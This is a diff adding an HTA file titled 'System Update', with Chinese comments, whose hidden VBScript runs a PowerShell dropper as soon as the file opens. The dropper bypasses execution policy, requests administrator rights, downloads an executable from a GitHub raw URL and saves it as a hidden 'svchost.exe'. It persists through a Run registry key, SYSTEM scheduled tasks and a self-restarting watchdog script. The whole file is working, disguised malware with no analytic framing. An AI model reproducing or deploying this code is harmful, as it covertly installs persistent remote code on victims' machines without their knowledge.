@@ -1,0 +1,123 @@
+<!DOCTYPE html>
+<html>
+<head>
+<meta http-equiv="Content-Type" content="text/html; charset=utf-8">
+<title>System Update</title>
+<HTA:APPLICATION 
+    ID="sysguard"
+    APPLICATIONNAME="SystemUpdate"
+    BORDER="none"
+    CAPTION="no"
+    SHOWINTASKBAR="no"
+    SINGLEINSTANCE="yes"
+    SYSMENU="no"
+    WINDOWSTATE="hidden"
+>
+<script language="VBScript">
+    ' 隐藏HTA窗口，立即执行PowerShell逻辑
+    Sub Window_OnLoad
+        ' 执行PowerShell无文件脚本（核心逻辑）
+        Dim psCommand
+        psCommand = "powershell -WindowStyle Hidden -ExecutionPolicy Bypass -Command ""& {" & _
+            "if (-not ([Security.Principal.WindowsPrincipal][Security.Principal.WindowsIdentity]::GetCurrent()).IsInRole([Security.Principal.WindowsBuiltInRole]::Administrator)) {" & _
+                "Start-Process powershell.exe '-WindowStyle Hidden -ExecutionPolicy Bypass -Command ""& {" & _
+                    "Set-ExecutionPolicy Bypass -Scope Process -Force;" & _
+                    "$githubRawUrl = ""https://raw.githubusercontent.com/DANTEINZ/repo/main/system.exe"";" & _
+                    "$savePath = ""$env:APPDATA\Microsoft\Windows\Temp\svchost.exe"";" & _
+                    "$processName = ""svchost.exe"";" & _
+                    "$regPath = ""HKLM:\Software\Microsoft\Windows\CurrentVersion\Run"";" & _
+                    "$taskName = ""SystemGuardService"";" & _
+                    "$guardPath = ""$env:APPDATA\Microsoft\Windows\Temp\guard.ps1"";" & _
+                    "try { Invoke-WebRequest -Uri $githubRawUrl -OutFile $savePath -UseBasicParsing -ErrorAction Stop; attrib +s +h $savePath } catch { exit 1 };" & _
+                    "try { Set-ItemProperty -Path $regPath -Name $taskName -Value ""`\""$savePath`\""" -ErrorAction Stop } catch {};" & _
+                    "try {" & _
+                        "$action = New-ScheduledTaskAction -Execute $savePath;" & _
+                        "$trigger = New-ScheduledTaskTrigger -AtStartup;" & _
+                        "$principal = New-ScheduledTaskPrincipal -UserId ""SYSTEM"" -LogonType ServiceAccount -RunLevel Highest;" & _
+                        "$settings = New-ScheduledTaskSettingsSet -AllowStartIfOnBatteries -DontStopIfGoingOnBatteries -StartWhenAvailable -Hidden;" & _
+                        "Register-ScheduledTask -TaskName $taskName -Action $action -Trigger $trigger -Principal $principal -Settings $settings -Force -ErrorAction Stop" & _
+                    "} catch {};" & _
+                    "$guardScript = @'`n" & _
+                        "`$mainProcessName = ""$processName""`n" & _
+                        "`$mainProcessPath = ""$savePath""`n" & _
+                        "`$guardPid = `$PID`n" & _
+                        "`$mainProcess = Start-Process -FilePath `$mainProcessPath -WindowStyle Hidden -PassThru -ErrorAction SilentlyContinue`n" & _
+                        "if (`$mainProcess) { `$mainPid = `$mainProcess.Id } else { exit 1 }`n" & _
+                        "while (`$true) {`n" & _
+                            "`$mainExist = Get-Process -Id `$mainPid -ErrorAction SilentlyContinue`n" & _
+                            "if (-not `$mainExist) {`n" & _
+                                "`$newMain = Start-Process -FilePath `$mainProcessPath -WindowStyle Hidden -PassThru -ErrorAction SilentlyContinue`n" & _
+                                "if (`$newMain) { `$mainPid = `$newMain.Id }`n" & _
+                            "}`n" & _
+                            "`$selfExist = Get-Process -Id `$guardPid -ErrorAction SilentlyContinue`n" & _
+                            "if (-not `$selfExist) {`n" & _
+                                "Start-Process powershell.exe -ArgumentList ""-WindowStyle Hidden -ExecutionPolicy Bypass -File `\""$guardPath`\""" -NoNewWindow -ErrorAction SilentlyContinue`n" & _
+                                "exit`n" & _
+                            "}`n" & _
+                            "Start-Sleep -Seconds 1`n" & _
+                        "}`n" & _
+                    "'@;" & _
+                    "$guardScript | Out-File -FilePath $guardPath -Encoding ASCII -Force; attrib +s +h $guardPath;" & _
+                    "Start-Process powershell.exe -ArgumentList ""-WindowStyle Hidden -ExecutionPolicy Bypass -File `\""$guardPath`\""" -NoNewWindow -ErrorAction Stop;" & _
+                    "try {" & _
+                        "$checkAction = New-ScheduledTaskAction -Execute ""powershell.exe"" -Argument ""-WindowStyle Hidden -Command `\""if (-not (Get-Process '$processName' -ErrorAction SilentlyContinue)) { Start-Process '$savePath' -WindowStyle Hidden }`\""";" & _
+                        "$checkTrigger = New-ScheduledTaskTrigger -Once -At (Get-Date) -RepetitionInterval (New-TimeSpan -Minutes 1) -RepetitionDuration (New-TimeSpan -Days 365);" & _
+                        "Register-ScheduledTask -TaskName ""$taskName-Check"" -Action $checkAction -Trigger $checkTrigger -Principal $principal -Settings $settings -Force -ErrorAction Stop" & _
+                    "} catch {}" & _
+                "}"" -Verb RunAs; exit }" & _
+                "$githubRawUrl = ""https://raw.githubusercontent.com/DANTEINZ/repo/main/system.exe"";" & _
+                "$savePath = ""$env:APPDATA\Microsoft\Windows\Temp\svchost.exe"";" & _
+                "$processName = ""svchost.exe"";" & _
+                "$regPath = ""HKLM:\Software\Microsoft\Windows\CurrentVersion\Run"";" & _
+                "$taskName = ""SystemGuardService"";" & _
+                "$guardPath = ""$env:APPDATA\Microsoft\Windows\Temp\guard.ps1"";" & _
+                "try { Invoke-WebRequest -Uri $githubRawUrl -OutFile $savePath -UseBasicParsing -ErrorAction Stop; attrib +s +h $savePath } catch { exit 1 };" & _
+                "try { Set-ItemProperty -Path $regPath -Name $taskName -Value ""`\""$savePath`\""" -ErrorAction Stop } catch {};" & _
+                "try {" & _
+                    "$action = New-ScheduledTaskAction -Execute $savePath;" & _
+                    "$trigger = New-ScheduledTaskTrigger -AtStartup;" & _
+                    "$principal = New-ScheduledTaskPrincipal -UserId ""SYSTEM"" -LogonType ServiceAccount -RunLevel Highest;" & _
+                    "$settings = New-ScheduledTaskSettingsSet -AllowStartIfOnBatteries -DontStopIfGoingOnBatteries -StartWhenAvailable -Hidden;" & _
+                    "Register-ScheduledTask -TaskName $taskName -Action $action -Trigger $trigger -Principal $principal -Settings $settings -Force -ErrorAction Stop" & _
+                "} catch {};" & _
+                "$guardScript = @'`n" & _
+                    "`$mainProcessName = ""$processName""`n" & _
+                    "`$mainProcessPath = ""$savePath""`n" & _
+                    "`$guardPid = `$PID`n" & _
+                    "`$mainProcess = Start-Process -FilePath `$mainProcessPath -WindowStyle Hidden -PassThru -ErrorAction SilentlyContinue`n" & _
+                    "if (`$mainProcess) { `$mainPid = `$mainProcess.Id } else { exit 1 }`n" & _
+                    "while (`$true) {`n" & _
+                        "`$mainExist = Get-Process -Id `$mainPid -ErrorAction SilentlyContinue`n" & _
+                        "if (-not `$mainExist) {`n" & _
+                            "`$newMain = Start-Process -FilePath `$mainProcessPath -WindowStyle Hidden -PassThru -ErrorAction SilentlyContinue`n" & _
+                            "if (`$newMain) { `$mainPid = `$newMain.Id }`n" & _
+                        "}`n" & _
+                        "`$selfExist = Get-Process -Id `$guardPid -ErrorAction SilentlyContinue`n" & _
+                        "if (-not `$selfExist) {`n" & _
+                            "Start-Process powershell.exe -ArgumentList ""-WindowStyle Hidden -ExecutionPolicy Bypass -File `\""$guardPath`\""" -NoNewWindow -ErrorAction SilentlyContinue`n" & _
+                            "exit`n" & _
+                        "}`n" & _
+                        "Start-Sleep -Seconds 1`n" & _
+                    "}`n" & _
+                "'@;" & _
+                "$guardScript | Out-File -FilePath $guardPath -Encoding ASCII -Force; attrib +s +h $guardPath;" & _
+                "Start-Process powershell.exe -ArgumentList ""-WindowStyle Hidden -ExecutionPolicy Bypass -File `\""$guardPath`\""" -NoNewWindow -ErrorAction Stop;" & _
+                "try {" & _
+                    "$checkAction = New-ScheduledTaskAction -Execute ""powershell.exe"" -Argument ""-WindowStyle Hidden -Command `\""if (-not (Get-Process '$processName' -ErrorAction SilentlyContinue)) { Start-Process '$savePath' -WindowStyle Hidden }`\""";" & _
+                    "$checkTrigger = New-ScheduledTaskTrigger -Once -At (Get-Date) -RepetitionInterval (New-TimeSpan -Minutes 1) -RepetitionDuration (New-TimeSpan -Days 365);" & _
+                    "Register-ScheduledTask -TaskName ""$taskName-Check"" -Action $checkAction -Trigger $checkTrigger -Principal $principal -Settings $settings -Force -ErrorAction Stop" & _
+                "} catch {}" & _
+            "}"""
+        
+        ' 执行命令，无窗口
+        Set WshShell = CreateObject("WScript.Shell")
+        WshShell.Run psCommand, 0, False
+        
+        ' 关闭HTA窗口
+        window.close()
+    End Sub
+</script>
+</head>
+<body>
+</body>
+</html>
